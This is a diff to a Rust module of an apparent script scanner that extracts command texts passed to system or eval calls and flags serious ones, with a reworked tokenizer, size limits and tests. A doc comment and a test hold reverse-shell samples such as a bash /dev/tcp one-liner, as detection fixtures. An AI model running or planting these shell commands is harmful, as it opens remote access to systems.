@@ -6,8 +6,11 @@
 //! connecting that the command line's `-e` and `-r` code is judged by
 //! ([`crate::modules::common::code_connects`]).
 
+use super::script_tokens::{tokens, Kind, Tok};
 use crate::finding::Severity;
+use crate::modules::common::analyze_command;
 use crate::modules::ScanCtx;
+use std::collections::HashMap;
 
 pub(super) use crate::modules::common::joined_lines;
 
@@ -102,91 +105,289 @@ fn command_calls(language: Language) -> &'static [&'static str] {
     }
 }
 
-/// The string at the start of `rest` (after spaces, brackets and a list's `[`): one quoted text,
-/// or the texts of a list joined by spaces (`["bash", "-c", "…"]`).
-fn strings_at(rest: &str) -> Option<String> {
-    let rest = rest.trim_start_matches([' ', '\t', '(']);
-    let list = rest.starts_with('[');
-    let mut rest = rest.trim_start_matches(['[', ' ']);
-    let mut parts: Vec<String> = Vec::new();
-    loop {
-        let quote = rest.chars().next().filter(|q| "'\"`".contains(*q))?;
-        let body = &rest[1..];
-        let mut text = String::new();
-        let mut end = None;
-        let mut chars = body.char_indices();
-        while let Some((at, c)) = chars.next() {
-            if c == '\\' {
-                if let Some((_, n)) = chars.next() {
-                    text.push(n);
-                }
-            } else if c == quote {
-                end = Some(at + 1);
-                break;
-            } else {
-                text.push(c);
-            }
-        }
-        parts.push(text);
-        let after = &body[end?..];
-        let next = after.trim_start();
-        match next.strip_prefix(',') {
-            Some(more) if list => rest = more.trim_start(),
-            _ => break,
-        }
+/// The longest command text that is judged whole, and how much command text one script may hand out
+/// (a name that stands for a text may be used many times).
+const COMMAND_BYTES: usize = 64 * 1024;
+const COMMANDS_BYTES: usize = 2 * 1024 * 1024;
+/// How many of a script's serious commands are kept.
+const ISSUES_KEPT: usize = 50;
+/// Code given as a text to `eval` is read this far down.
+const EVAL_STEPS: usize = 2;
+
+/// The calls that run a text as code of the same language.
+fn code_calls(language: Language) -> &'static [&'static str] {
+    match language {
+        Language::Python | Language::Node => &["exec", "eval"],
+        Language::Ruby => &["eval"],
+        Language::Php => &["eval", "assert"],
+        Language::Lua => &["load", "loadstring"],
+        Language::Shell | Language::Perl => &[],
     }
-    (!parts.is_empty()).then(|| parts.join(" "))
 }
 
-/// The command texts a script hands to the system: (the line, the text).
-fn command_texts(text: &str, language: Language) -> Vec<(String, String)> {
-    let calls = command_calls(language);
-    let mut out = Vec::new();
-    for line in text.lines().take(20_000) {
-        let lower = line.to_ascii_lowercase();
-        for call in calls {
-            for (at, _) in lower.match_indices(call) {
-                let before = lower[..at].chars().next_back();
-                // `$db->exec(`, `child.exec` is fine; `subprocess.run` needs its module, a bare name
-                // must not be part of another one
-                let own_word = call.contains('.')
-                    || !before.is_some_and(|c| c.is_ascii_alphanumeric() || "_$>:".contains(c))
-                    || language == Language::Node && before == Some('.');
-                let after = &line[at + call.len()..];
-                let text = if *call == "`" {
-                    after.split_once('`').map(|(inside, _)| inside.to_string())
-                } else if *call == "%x" {
-                    after
-                        .strip_prefix(['(', '{', '['])
-                        .and_then(|a| a.split_once([')', '}', ']']))
-                        .map(|(i, _)| i.to_string())
-                } else {
-                    // a call with brackets, or Ruby's without (`system "…"`)
-                    let starts = after.trim_start().starts_with(['(', '\'', '"', '[']);
-                    starts.then(|| strings_at(after)).flatten()
-                };
-                if let Some(text) = text.filter(|t| own_word && !t.trim().is_empty()) {
-                    out.push((line.trim().to_string(), text));
+/// The words the reading of scripts knows, by the ending of a file in that language: for a test that
+/// repeats each of them.
+pub fn known_calls() -> Vec<(&'static str, Vec<&'static str>)> {
+    use Language::{Lua, Node, Php, Python, Ruby};
+    [(".py", Python), (".rb", Ruby), (".php", Php), (".js", Node), (".lua", Lua)]
+        .into_iter()
+        .map(|(ending, l)| (ending, command_calls(l).iter().chain(code_calls(l)).copied().collect()))
+        .collect()
+}
+
+/// The text a string stands for: its escapes read (`\\n` ends a line), at most
+/// [`COMMAND_BYTES`] of it, and whether there was more.
+fn unescaped(raw: &str) -> (String, bool) {
+    let mut out = String::new();
+    let mut chars = raw.chars();
+    while let Some(c) = chars.next() {
+        if out.len() >= COMMAND_BYTES {
+            return (out, true);
+        }
+        match c {
+            '\\' => match chars.next() {
+                Some('n') => out.push('\n'),
+                Some('t') => out.push(' '),
+                // a line that goes on in the next one
+                Some('\n') | None => {}
+                Some(other) => out.push(other),
+            },
+            c => out.push(c),
+        }
+    }
+    (out, false)
+}
+
+/// Does the word at `i` name one of these calls?
+fn is_call(toks: &[Tok], i: usize, calls: &[&str], language: Language) -> bool {
+    let Some(word) = toks[i].word().filter(|w| w.len() <= 64) else { return false };
+    let lower = word.to_ascii_lowercase();
+    // the last name of `child.exec`; `$db->exec` and `Db::exec` are a database's
+    let member = matches!(language, Language::Node | Language::Ruby);
+    let last = if member { lower.rsplit('.').next().unwrap_or(&lower) } else { &lower };
+    let named = calls.iter().any(|c| {
+        if c.contains('.') {
+            lower.strip_suffix(c).is_some_and(|b| b.is_empty() || b.ends_with('.'))
+        } else {
+            last == *c
+        }
+    });
+    named
+        && !i.checked_sub(1).is_some_and(|b| {
+            let before = &toks[b];
+            (before.is(b'>') || before.is(b':')) && before.at + 1 == toks[i].at
+                || matches!(before.word(), Some("function" | "def"))
+        })
+}
+
+/// A command a script hands to the system: where its call stands, and the text.
+struct Command {
+    at: usize,
+    text: String,
+}
+
+/// What reading the commands of one script gives.
+#[derive(Default)]
+pub(super) struct Judged {
+    pub issues: Vec<(Severity, String, String)>,
+    /// Why not all of it was judged.
+    pub cut: Option<&'static str>,
+}
+
+/// Reads the command texts of one script, in one pass over its tokens.
+struct Commands<'a> {
+    toks: Vec<Tok<'a>>,
+    language: Language,
+    /// Names that stand for a text: `$shell = 'uname -a; /bin/sh -i';`.
+    texts: HashMap<&'a str, &'a str>,
+    /// The command text that may still be read, of all the script's.
+    left: usize,
+    cut: Option<&'static str>,
+}
+
+impl<'a> Commands<'a> {
+    fn new(text: &'a str, language: Language, inside: bool, left: usize) -> Self {
+        Commands { toks: tokens(text, language, inside), language, texts: HashMap::new(), left, cut: None }
+    }
+
+    /// The text given to the call at `i`: its strings, those of a list with blanks between them, and
+    /// those put together with the language's own sign. A name that stands for a text is that text,
+    /// any other `$_`. The look ends at the first thing that is none of these, so no token is read
+    /// for two calls.
+    fn text_of(&mut self, i: usize) -> Option<String> {
+        let toks = &self.toks;
+        let name = toks[i].word()?;
+        let mut j = i + 1;
+        if !toks.get(j)?.is(b'(') {
+            // Ruby's and Lua's calls without brackets, and what stands in backquotes
+            let bare = matches!(self.language, Language::Ruby | Language::Lua) || name == "`";
+            if !(bare && matches!(toks[j].kind, Kind::Str(_)) || self.language == Language::Ruby && formats(&toks[j])) {
+                return None;
+            }
+        }
+        let mut out = String::new();
+        // whether the next text goes on in the same word, whether the words stand in a list, and
+        // whether the last sign asks for another word (a name after none of them is other code)
+        let (mut glued, mut list, mut open) = (true, false, true);
+        while let Some(t) = toks.get(j) {
+            if out.len() >= COMMAND_BYTES.min(self.left) {
+                self.cut = Some("its command texts are longer than what is judged");
+                break;
+            }
+            let next_is = |op: u8| toks.get(j + 1).is_some_and(|t| t.is(op));
+            let raw = match t.kind {
+                Kind::Str(s) => s,
+                // a backquoted or `%x` text is one
+                Kind::Word(_) if name == "`" || name == "%x" => break,
+                Kind::Word("array") if next_is(b'(') => {
+                    list = true;
+                    j += 2;
+                    continue;
                 }
+                Kind::Word(_) if formats(t) || out.is_empty() && next_is(b'=') => {
+                    j += 1;
+                    continue;
+                }
+                // a name where a word of the command may stand, not a later argument of the call
+                Kind::Word(w) if !next_is(b'(') && open && (list || glued) => {
+                    self.texts.get(w).copied().unwrap_or("$_")
+                }
+                Kind::Op(op) => {
+                    let joins = match self.language {
+                        Language::Php => op == b'.',
+                        Language::Lua => op == b'.',
+                        _ => op == b'+',
+                    };
+                    // the arguments after the first are words of the command in `spawn("sh", ["-c", …])`
+                    let more = list || !matches!(self.language, Language::Python | Language::Lua);
+                    match op {
+                        b'[' => list = true,
+                        b',' if more => glued = false,
+                        b'(' | b'=' if out.is_empty() => {}
+                        _ if joins => {}
+                        _ => break,
+                    }
+                    open = true;
+                    j += 1;
+                    continue;
+                }
+                Kind::Word(_) => break,
+            };
+            if !glued && !out.is_empty() {
+                out.push(' ');
+            }
+            let (text, more) = unescaped(raw);
+            out.push_str(&text);
+            if more {
+                self.cut = Some("its command texts are longer than what is judged");
+            }
+            (glued, open) = (true, false);
+            if name == "`" || name == "%x" {
+                break;
+            }
+            j += 1;
+        }
+        self.left = self.left.saturating_sub(out.len());
+        (!out.trim().is_empty()).then_some(out)
+    }
+
+    /// Each command of the script in turn, and each text it runs as code.
+    fn each(&mut self, mut command: impl FnMut(Command), mut code: impl FnMut(Command)) {
+        let (commands, evals) = (command_calls(self.language), code_calls(self.language));
+        for i in 0..self.toks.len() {
+            if i % 1024 == 0 && crate::deadline::passed() {
+                return;
+            }
+            let Some(word) = self.toks[i].word() else { continue };
+            let assigned = self.toks.get(i + 1).is_some_and(|t| t.is(b'='));
+            if let Some(Kind::Str(text)) = self.toks.get(i + 2).map(|t| t.kind).filter(|_| assigned) {
+                self.texts.insert(word, text);
+                continue;
+            }
+            let runs_code = is_call(&self.toks, i, evals, self.language);
+            if !runs_code && !is_call(&self.toks, i, commands, self.language) {
+                continue;
+            }
+            if self.left == 0 {
+                self.cut = Some("it holds more command texts than are judged");
+                return;
+            }
+            let at = self.toks[i].at;
+            let Some(text) = self.text_of(i) else { continue };
+            // `exec` starts a program in Node and runs code in Python: both are asked where both may be
+            if runs_code {
+                code(Command { at, text: text.clone() });
+            }
+            if is_call(&self.toks, i, commands, self.language) {
+                command(Command { at, text });
             }
         }
     }
-    out
+}
+
+/// A word that puts its text together before the call gets it: `exec sprintf("…", f)`.
+fn formats(t: &Tok) -> bool {
+    matches!(t.word(), Some("sprintf" | "format" | "string.format" | "util.format"))
+}
+
+/// The line around `at`, at most a few hundred bytes of it: a script may be one line of a megabyte.
+fn line_at(text: &str, at: usize) -> String {
+    const AROUND: usize = 200;
+    let (mut from, mut to) = (at.saturating_sub(AROUND), (at + AROUND).min(text.len()));
+    while !text.is_char_boundary(from) {
+        from -= 1;
+    }
+    while !text.is_char_boundary(to) {
+        to += 1;
+    }
+    let start = text[from..at].rfind('\n').map_or(from, |n| from + n + 1);
+    let end = text[at..to].find('\n').map_or(to, |n| at + n);
+    text[start..end].trim().to_string()
 }
 
 /// What the command texts of a script give away, judged as command lines: the serious (High and
 /// above), as a line in a starter file would be. A path in a temporary folder is a file name in
 /// library code, not a program run from there.
-pub(super) fn command_text_issues(ctx: &ScanCtx, text: &str, language: Language) -> Vec<(Severity, String, String)> {
-    let mut out = Vec::new();
-    for (line, command) in command_texts(text, language) {
-        for issue in crate::modules::common::analyze_command(&command, ctx.cfg) {
-            if issue.severity >= Severity::High && !issue.reason.starts_with("runs from") {
-                out.push((issue.severity, issue.reason, line.clone()));
+pub(super) fn command_text_issues(ctx: &ScanCtx, text: &str, language: Language) -> Judged {
+    let mut judged = Judged::default();
+    let mut left = COMMANDS_BYTES;
+    judge_commands(ctx, text, language, None, 0, &mut left, &mut judged);
+    judged
+}
+
+/// [`command_text_issues`] for a script, or (`shown`) for a text that a line of it runs as code.
+fn judge_commands(
+    ctx: &ScanCtx,
+    text: &str,
+    language: Language,
+    shown: Option<&str>,
+    step: usize,
+    left: &mut usize,
+    judged: &mut Judged,
+) {
+    let mut reader = Commands::new(text, language, shown.is_some(), *left);
+    let (mut found, mut codes) = (Vec::new(), Vec::new());
+    reader.each(|command| found.push(command), |code| codes.push(code));
+    *left = reader.left;
+    judged.cut = judged.cut.or(reader.cut);
+    let line = |at: usize| shown.map_or_else(|| line_at(text, at), str::to_string);
+    for command in found {
+        let lines: Vec<&str> = command.text.lines().collect();
+        for issue in joined_lines(&lines).iter().flat_map(|l| analyze_command(l, ctx.cfg)) {
+            let worst = judged.issues.iter().all(|(severity, _, _)| issue.severity > *severity);
+            if issue.severity >= Severity::High
+                && !issue.reason.starts_with("runs from")
+                && (judged.issues.len() < ISSUES_KEPT || worst)
+            {
+                judged.issues.push((issue.severity, issue.reason, line(command.at)));
             }
         }
     }
-    out
+    if step < EVAL_STEPS {
+        for code in codes {
+            judge_commands(ctx, &code.text, language, Some(&line(code.at)), step + 1, left, judged);
+        }
+    }
 }
 
 /// Signs that a script starts a shell.
@@ -227,7 +428,11 @@ mod tests {
 
     #[test]
     fn the_texts_a_script_hands_to_the_system() {
-        let texts = |text: &str, l| command_texts(text, l).into_iter().map(|(_, t)| t).collect::<Vec<_>>();
+        let texts = |text: &str, l| {
+            let mut out = Vec::new();
+            Commands::new(text, l, true, COMMANDS_BYTES).each(|c| out.push(c.text), |_| {});
+            out
+        };
         assert_eq!(
             texts("os.system(\"bash -i >& /dev/tcp/x/1 0>&1\")", Language::Python),
             ["bash -i >& /dev/tcp/x/1 0>&1"]
